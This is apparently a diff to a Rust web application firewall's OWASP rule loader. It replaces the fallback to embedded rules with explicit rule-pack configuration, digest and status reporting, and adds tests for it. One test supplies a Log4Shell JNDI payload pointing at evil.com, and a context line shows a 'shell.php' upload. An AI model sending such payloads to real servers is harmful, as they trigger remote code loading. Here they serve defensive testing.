@@ -40,7 +40,9 @@ use serde::Deserialize;
 use tracing::{debug, error, info, warn};
 
 use waf_common::content_type_policy;
-use waf_common::{DetectionResult, OwaspConfig, Phase, RequestCtx, ResponseCtx, is_form_urlencoded, split_form_args};
+use waf_common::{
+    DetectionResult, OwaspConfig, Phase, RequestCtx, ResponseCtx, RulePack, is_form_urlencoded, split_form_args,
+};
 
 use super::body_processors;
 use super::content_security::budget::CrsBodyDeadline;
@@ -50,6 +52,9 @@ use crate::audit_log::{AuditLogSink, RuleHit, ScorePhase, ScoreVerdict};
 use crate::engine::BodyWindow;
 
 mod ascii_classes;
+mod pack;
+
+pub use pack::{PACK_MANIFEST_FILE, PackManifest, RulePackInfo, RulePackSource, RulePackStatus};
 
 /// How many contributing rules are named in the `detail` of a score-triggered
 /// block before the list is elided.
@@ -60,20 +65,18 @@ mod ascii_classes;
 /// explicit in the text, never silent.
 const MAX_NAMED_CONTRIBUTORS: usize = 12;
 
-/// Default on-disk location of the converted CRS rule set.
-const DEFAULT_RULES_DIR: &str = "rules/owasp-crs";
-
 /// Sub-directory of the rule set holding `pm_from_file` wordlists.
 const DATA_SUBDIR: &str = "data";
 
 /// Origin label used when rules come from an in-memory YAML string.
 const INLINE_ORIGIN: &str = "<inline yaml>";
 
-/// Origin label for the compiled-in fallback rule set.
-const EMBEDDED_ORIGIN: &str = "<embedded fallback>";
+/// Origin label for the compiled-in minimal rule set.
+const EMBEDDED_ORIGIN: &str = "<embedded minimal pack>";
 
-// ── Minimal embedded fallback rules ──────────────────────────────────────────
-// Used when the rules/owasp-crs/ directory cannot be found at runtime.
+// ── Minimal embedded rules ────────────────────────────────────────────────────
+// Used only when `[owasp] rule_pack = "minimal"` selects them (A10); a missing
+// or broken rule pack directory is never replaced by them.
 
 const EMBEDDED_RULES_YAML: &str = r#"
 version: "1.0"
@@ -447,8 +450,9 @@ pub struct LoadSummary {
     pub rejected: Vec<RejectedRule>,
     /// Sources that failed to read/parse (their rules are entirely absent).
     pub source_errors: Vec<SourceError>,
-    /// `true` when the minimal compiled-in rule set was used instead of the
-    /// on-disk CRS.
+    /// `true` when the minimal compiled-in rule set is loaded. Since A10 that
+    /// only happens when `[owasp] rule_pack = "minimal"` selects it; the
+    /// field keeps its name for the admin API.
     pub used_embedded_fallback: bool,
     /// Rules whose `severity:` was absent or not a name this engine knows.
     ///
@@ -4586,6 +4590,7 @@ impl Loader {
             }
         }
         let by_id = build_rule_index(&rules, &response_rules);
+        let pack = RulePackInfo::inline(&self.summary, rules.len().saturating_add(response_rules.len()));
         OWASPCheck {
             rules,
             response_rules,
@@ -4594,6 +4599,7 @@ impl Loader {
             by_id,
             overrides: ArcSwapOption::empty(),
             summary: self.summary,
+            pack,
             scoring: AnomalyScoring::default(),
             audit: None,
             generation: NEXT_GENERATION.fetch_add(1, Ordering::Relaxed),
@@ -4741,6 +4747,9 @@ pub struct OWASPCheck {
     /// header of `checks/bot.rs` for why this is an `ArcSwap` and not a lock.
     overrides: ArcSwapOption<OverrideSnapshot>,
     summary: LoadSummary,
+    /// Where the rules came from, their digest, and whether the pack is what
+    /// the configuration asked for (A10).
+    pack: RulePackInfo,
     /// Severity weights and the blocking threshold. Defaults to the upstream
     /// CRS v4.25.0 numbers; [`Self::with_config`] replaces them from the TOML.
     scoring: AnomalyScoring,
@@ -4759,54 +4768,50 @@ pub struct OWASPCheck {
 static NEXT_GENERATION: AtomicU64 = AtomicU64::new(0);
 
 impl OWASPCheck {
-    /// Create by loading rules from `rules/owasp-crs/` relative to the
-    /// current working directory.
+    /// Load the rule pack `cfg` selects and apply its scoring and policy
+    /// settings — the one constructor the engine and the CLI use (A10).
     ///
-    /// # Degradation policy
+    /// `rule_pack = "crs"` reads the directory at `cfg.rules_dir`, which
+    /// `waf_common::load_config` has already resolved against the
+    /// configuration file; the working directory plays no part. A directory
+    /// that is not configured, cannot be read, or yields no rule leaves the
+    /// CRS **empty** — it is not replaced by the minimal pack — and the pack
+    /// reports [`RulePackStatus::Missing`], which the readiness probe turns
+    /// into 503. The other ~17 detection phases keep running either way, so a
+    /// configuration defect is loud but never an outage. `rule_pack =
+    /// "minimal"` is the only way to get the minimal pack.
     ///
-    /// The check is one of ~18 detection phases in front of customer traffic,
-    /// and this constructor is infallible by construction (the engine builds
-    /// it during startup wiring), so a broken rule set must not translate into
-    /// "block every request" — that would turn a configuration defect into a
-    /// total outage while the other phases still work.  Instead the load is
-    /// *loud*: unreadable sources are `ERROR`, rejected rules are `WARN` with
-    /// their ids, and [`LoadSummary::is_degraded`] exposes the state for
-    /// health reporting.  When the directory yields zero enforceable rules the
-    /// minimal embedded set is substituted (strictly better than none) and the
-    /// substitution is logged at `ERROR` and recorded in the summary.
-    pub fn new() -> Self {
-        let dir = Path::new(DEFAULT_RULES_DIR);
-        if !dir.is_dir() {
-            warn!(
-                "{DEFAULT_RULES_DIR}/ not found; using the minimal embedded OWASP rule set — \
-                 full CRS coverage is NOT active"
-            );
-            return Self::embedded_fallback(LoadSummary::default());
-        }
-
-        let loaded = Self::from_directory(dir);
-        if loaded.rule_count() > 0 {
-            return loaded;
-        }
-
-        error!(
-            "{DEFAULT_RULES_DIR}/ exists but produced 0 enforceable rules ({} declared, {} rejected, \
-             {} unreadable source(s)); substituting the minimal embedded rule set — CRS coverage is effectively OFF",
-            loaded.summary.attempted,
-            loaded.summary.rejected.len(),
-            loaded.summary.source_errors.len()
+    /// The pack's identity — path, digest, compiled and rejected counts,
+    /// status — is written to the log here.
+    pub fn from_config(cfg: &OwaspConfig) -> Self {
+        let check = match cfg.rule_pack {
+            RulePack::Minimal => Self::minimal(),
+            RulePack::Crs => cfg
+                .rules_dir
+                .as_deref()
+                .map_or_else(Self::unconfigured, Self::from_directory),
+        };
+        check.pack.announce(
+            check.request_rule_count(),
+            check.response_rule_count(),
+            check.summary.rejected.len(),
         );
-        Self::embedded_fallback(loaded.summary)
+        check.with_config(cfg)
     }
 
-    /// Compile the embedded rule set, carrying `prior` diagnostics forward so
-    /// the failed on-disk attempt stays visible in [`Self::load_summary`].
-    fn embedded_fallback(prior: LoadSummary) -> Self {
+    /// The minimal pack compiled into the binary: three rules (a method
+    /// allowlist, a 10 MB body ceiling and `Log4Shell`), no CRS coverage.
+    pub fn minimal() -> Self {
         let mut check = Self::from_yaml_at(EMBEDDED_RULES_YAML, EMBEDDED_ORIGIN, None);
         check.summary.used_embedded_fallback = true;
-        check.summary.attempted = check.summary.attempted.saturating_add(prior.attempted);
-        check.summary.rejected.extend(prior.rejected);
-        check.summary.source_errors.extend(prior.source_errors);
+        check.pack = RulePackInfo::minimal(EMBEDDED_RULES_YAML);
+        check
+    }
+
+    /// No rule pack configured: an empty CRS, reported missing.
+    fn unconfigured() -> Self {
+        let mut check = Loader::new(None).finish("<no rule pack configured>");
+        check.pack = RulePackInfo::unconfigured();
         check
     }
 
@@ -4837,7 +4842,14 @@ impl OWASPCheck {
             Err(err) => loader.push_source_error(dir.display().to_string(), err.to_string()),
         }
 
-        loader.finish(&dir.display().to_string())
+        let mut check = loader.finish(&dir.display().to_string());
+        check.pack = RulePackInfo::directory(
+            dir,
+            &check.summary,
+            check.request_rule_count(),
+            check.response_rule_count(),
+        );
+        check
     }
 
     /// Create from a YAML string (single-document, `RuleSet` format).
@@ -4861,8 +4873,9 @@ impl OWASPCheck {
         loader.finish(origin)
     }
 
-    /// Try to load from a single YAML file, falling back to defaults on error.
-    pub fn from_file_or_default(path: &Path) -> Self {
+    /// Load a single YAML rule file. An unreadable file is recorded as a
+    /// source error and yields an empty rule set; nothing is substituted.
+    pub fn from_file(path: &Path) -> Self {
         match std::fs::read_to_string(path) {
             Ok(content) => {
                 debug!("Loading OWASP rules from {}", path.display());
@@ -4873,11 +4886,9 @@ impl OWASPCheck {
                 )
             }
             Err(e) => {
-                warn!(
-                    "Cannot read OWASP rule file {} ({e}); falling back to the default rule set",
-                    path.display()
-                );
-                Self::new()
+                let mut loader = Loader::new(None);
+                loader.push_source_error(path.display().to_string(), e.to_string());
+                loader.finish(&path.display().to_string())
             }
         }
     }
@@ -4907,6 +4918,11 @@ impl OWASPCheck {
     /// reasons and affected rule ids, and unreadable sources.
     pub const fn load_summary(&self) -> &LoadSummary {
         &self.summary
+    }
+
+    /// The identity and status of the loaded rule pack (A10).
+    pub const fn pack(&self) -> &RulePackInfo {
+        &self.pack
     }
 
     // ── Operator overrides ────────────────────────────────────────────────────
@@ -5449,12 +5465,6 @@ fn leading_contributor<'a, 'r>(contributions: &'a [Contribution<'r>]) -> Option<
         Some(best) if best.score >= candidate.score => Some(best),
         _ => Some(candidate),
     })
-}
-
-impl Default for OWASPCheck {
-    fn default() -> Self {
-        Self::new()
-    }
 }
 
 impl Check for OWASPCheck {
@@ -6277,15 +6287,15 @@ mod tests {
     }
 
     #[test]
-    fn test_invalid_method_blocked() {
-        let checker = OWASPCheck::new();
+    fn minimal_pack_blocks_an_invalid_method() {
+        let checker = OWASPCheck::minimal();
         let ctx = make_ctx("FOOBAR", "/", 0);
         assert!(checker.check(&ctx).is_some(), "FOOBAR method should be blocked");
     }
 
     #[test]
-    fn test_valid_method_allowed() {
-        let checker = OWASPCheck::new();
+    fn minimal_pack_allows_the_standard_methods() {
+        let checker = OWASPCheck::minimal();
         for method in &["GET", "POST", "PUT", "DELETE", "PATCH", "HEAD", "OPTIONS"] {
             let ctx = make_ctx(method, "/", 0);
             assert!(
@@ -6296,15 +6306,15 @@ mod tests {
     }
 
     #[test]
-    fn test_large_body_blocked() {
-        let checker = OWASPCheck::new();
+    fn minimal_pack_blocks_a_large_body() {
+        let checker = OWASPCheck::minimal();
         let ctx = make_ctx("POST", "/upload", 11 * 1024 * 1024); // 11 MB
         assert!(checker.check(&ctx).is_some(), "11MB body should be blocked");
     }
 
     #[test]
-    fn test_log4shell_blocked() {
-        let checker = OWASPCheck::new();
+    fn minimal_pack_blocks_log4shell() {
+        let checker = OWASPCheck::minimal();
         let mut ctx = make_ctx("GET", "/", 0);
         ctx.path = "${jndi:ldap://evil.com/a}".into();
         assert!(checker.check(&ctx).is_some());
@@ -6839,17 +6849,179 @@ rules:
         assert!(summary.is_degraded());
     }
 
+    /// A10: the minimal pack is what `minimal()` loads, and it says so.
     #[test]
-    fn embedded_fallback_is_flagged_in_the_summary() {
-        // Tests run from the crate directory, where `rules/owasp-crs/` does not
-        // exist, so `new()` takes the embedded-fallback path.
-        let checker = OWASPCheck::new();
-        assert!(checker.rule_count() > 0, "fallback must still enforce something");
+    fn minimal_pack_is_flagged_in_the_summary_and_the_pack() {
+        let checker = OWASPCheck::minimal();
+        assert_eq!(checker.rule_count(), 3, "the minimal pack has three rules");
+        assert!(checker.load_summary().used_embedded_fallback);
+        assert_eq!(checker.pack().status, RulePackStatus::Minimal);
+        assert_eq!(checker.pack().source, RulePackSource::Minimal);
         assert!(
-            checker.load_summary().used_embedded_fallback,
-            "fallback substitution must be visible in the summary"
+            checker
+                .pack()
+                .digest
+                .as_deref()
+                .is_some_and(|d| d.starts_with("sha256:"))
         );
-        assert!(checker.load_summary().is_degraded());
+        assert!(
+            checker.pack().is_ready(false),
+            "an explicitly selected minimal pack is ready"
+        );
+    }
+
+    /// A10: a missing pack directory is an empty CRS reported missing, never
+    /// the minimal pack, and the path that was tried is in the problems.
+    #[test]
+    fn a_missing_pack_directory_is_not_replaced_by_the_minimal_pack() {
+        let missing = Path::new(env!("CARGO_MANIFEST_DIR")).join("does-not-exist-owasp-rules");
+        let checker = OWASPCheck::from_config(&OwaspConfig {
+            rules_dir: Some(missing.clone()),
+            ..OwaspConfig::default()
+        });
+        assert_eq!(checker.rule_count(), 0, "no substitute rules");
+        assert!(!checker.load_summary().used_embedded_fallback);
+        let pack = checker.pack();
+        assert_eq!(pack.status, RulePackStatus::Missing);
+        assert_eq!(pack.path.as_deref(), Some(missing.as_path()));
+        assert!(
+            pack.problems.iter().any(|p| p.contains(&missing.display().to_string())),
+            "{:?}",
+            pack.problems
+        );
+        assert!(
+            !pack.is_ready(false) && !pack.is_ready(true),
+            "a missing pack is never ready"
+        );
+    }
+
+    /// A10: with no directory configured (no configuration file was loaded)
+    /// nothing is read from the working directory.
+    #[test]
+    fn an_unconfigured_pack_is_missing() {
+        let checker = OWASPCheck::from_config(&OwaspConfig::default());
+        assert_eq!(checker.rule_count(), 0);
+        assert_eq!(checker.pack().status, RulePackStatus::Missing);
+        assert_eq!(checker.pack().source, RulePackSource::Unconfigured);
+    }
+
+    /// A10: `rule_pack = "minimal"` selects the minimal pack whatever
+    /// `rules_dir` says.
+    #[test]
+    fn the_minimal_pack_is_selected_by_configuration() {
+        let checker = OWASPCheck::from_config(&OwaspConfig {
+            rule_pack: waf_common::RulePack::Minimal,
+            rules_dir: Some(crs_dir()),
+            ..OwaspConfig::default()
+        });
+        assert_eq!(checker.rule_count(), 3);
+        assert_eq!(checker.pack().status, RulePackStatus::Minimal);
+    }
+
+    /// A10: the shipped pack meets its manifest, carries a stable digest, and
+    /// its three engine-limit rejections do not degrade it.
+    #[test]
+    fn the_shipped_pack_is_complete_against_its_manifest() {
+        let checker = OWASPCheck::from_directory(&crs_dir());
+        let pack = checker.pack();
+        assert_eq!(pack.status, RulePackStatus::Complete, "{:?}", pack.problems);
+        let manifest = pack.manifest.as_ref().expect("the shipped pack has a manifest");
+        assert_eq!(manifest.declared, checker.load_summary().attempted);
+        assert_eq!(manifest.request_rules, checker.request_rule_count());
+        assert_eq!(manifest.response_rules, checker.response_rule_count());
+        let again = OWASPCheck::from_directory(&crs_dir());
+        assert_eq!(pack.digest, again.pack().digest, "the digest is deterministic");
+        assert!(pack.files > 20, "sources, wordlists and the manifest are covered");
+    }
+
+    /// Scratch pack directory for the A10 tests, removed on drop.
+    struct ScratchPack(PathBuf);
+
+    impl ScratchPack {
+        fn new(name: &str) -> Self {
+            let dir = std::env::temp_dir().join(format!("prx-waf-pack-{name}-{}", std::process::id()));
+            let _ = std::fs::remove_dir_all(&dir);
+            std::fs::create_dir_all(&dir).expect("scratch pack dir");
+            Self(dir)
+        }
+
+        fn write(&self, name: &str, text: &str) {
+            std::fs::write(self.0.join(name), text).expect("write scratch pack file");
+        }
+    }
+
+    impl Drop for ScratchPack {
+        fn drop(&mut self) {
+            let _ = std::fs::remove_dir_all(&self.0);
+        }
+    }
+
+    /// A10: a pack that lost rules against its manifest, one without a
+    /// manifest, and one with a broken source are degraded; the operator's
+    /// `ready_when_degraded` decides readiness, and editing a file changes
+    /// the digest.
+    #[test]
+    fn incomplete_packs_are_degraded() {
+        let one_rule = single_rule_yaml("path", "contains", "evil");
+        let manifest = "name = \"scratch\"\ndeclared = 2\nrequest_rules = 2\nresponse_rules = 0\n";
+
+        let short = ScratchPack::new("short");
+        short.write("a.yaml", &one_rule);
+        short.write(PACK_MANIFEST_FILE, manifest);
+        let checker = OWASPCheck::from_directory(&short.0);
+        let pack = checker.pack();
+        assert_eq!(checker.rule_count(), 1);
+        assert_eq!(pack.status, RulePackStatus::Degraded);
+        assert!(
+            pack.problems.iter().any(|p| p.contains("expects at least 2")),
+            "{:?}",
+            pack.problems
+        );
+        assert!(!pack.is_ready(false));
+        assert!(pack.is_ready(true));
+        let before = pack.digest.clone();
+        short.write("a.yaml", &one_rule.replace("evil", "wicked"));
+        assert_ne!(
+            OWASPCheck::from_directory(&short.0).pack().digest,
+            before,
+            "content is in the digest"
+        );
+
+        let unlisted = ScratchPack::new("unlisted");
+        unlisted.write("a.yaml", &one_rule);
+        let pack = OWASPCheck::from_directory(&unlisted.0).pack().clone();
+        assert_eq!(pack.status, RulePackStatus::Degraded);
+        assert!(
+            pack.problems.iter().any(|p| p.contains(PACK_MANIFEST_FILE)),
+            "{:?}",
+            pack.problems
+        );
+
+        let broken = ScratchPack::new("broken");
+        broken.write("a.yaml", &one_rule);
+        broken.write("b.yaml", "rules: [ this is not: valid: yaml");
+        broken.write(
+            PACK_MANIFEST_FILE,
+            "name = \"scratch\"\ndeclared = 1\nrequest_rules = 1\nresponse_rules = 0\n",
+        );
+        let pack = OWASPCheck::from_directory(&broken.0).pack().clone();
+        assert_eq!(pack.status, RulePackStatus::Degraded);
+        assert!(
+            pack.problems.iter().any(|p| p.contains("failed to load")),
+            "{:?}",
+            pack.problems
+        );
+
+        let complete = ScratchPack::new("complete");
+        complete.write("a.yaml", &one_rule);
+        complete.write(
+            PACK_MANIFEST_FILE,
+            "name = \"scratch\"\ndeclared = 1\nrequest_rules = 1\nresponse_rules = 0\n",
+        );
+        assert_eq!(
+            OWASPCheck::from_directory(&complete.0).pack().status,
+            RulePackStatus::Complete
+        );
     }
 
     // ── B: newly supported fields ────────────────────────────────────────────
@@ -8075,7 +8247,7 @@ Content-Disposition: form-data; name=\"file\"; filename=\"shell.php\"\r\n\r\n\
     #[test]
     fn shipped_response_checks_are_inert_and_response_phase() {
         let path = Path::new(env!("CARGO_MANIFEST_DIR")).join("../../rules/modsecurity/response-checks.yaml");
-        let checker = OWASPCheck::from_file_or_default(&path);
+        let checker = OWASPCheck::from_file(&path);
         let summary = checker.load_summary();
 
         assert_eq!(summary.attempted, 12, "declared response-phase rules");
@@ -12931,12 +13103,21 @@ rules:
     /// The engine keeps one head memo per request in its inspection state: a
     /// header phase and ten body windows through the engine test the head
     /// values as often as one evaluation does. The engine here loads the
-    /// embedded rule set (the shipped one is resolved from the working
-    /// directory), which is enough to see the memo shared.
+    /// minimal pack, selected explicitly, which is enough to see the memo
+    /// shared.
     #[tokio::test]
     async fn the_engine_shares_one_head_memo_across_a_request() {
         let db = waf_storage::Database::connect_lazy_for_tests().expect("a lazy database");
-        let engine = crate::engine::WafEngine::new(Arc::new(db), crate::engine::WafEngineConfig::default());
+        let engine = crate::engine::WafEngine::new(
+            Arc::new(db),
+            crate::engine::WafEngineConfig {
+                owasp: OwaspConfig {
+                    rule_pack: waf_common::RulePack::Minimal,
+                    ..OwaspConfig::default()
+                },
+                ..crate::engine::WafEngineConfig::default()
+            },
+        );
         let check = engine.owasp_check();
         assert!(check.rule_count() > 0);
         let ctx = ten_window_ctx("engine-memo");
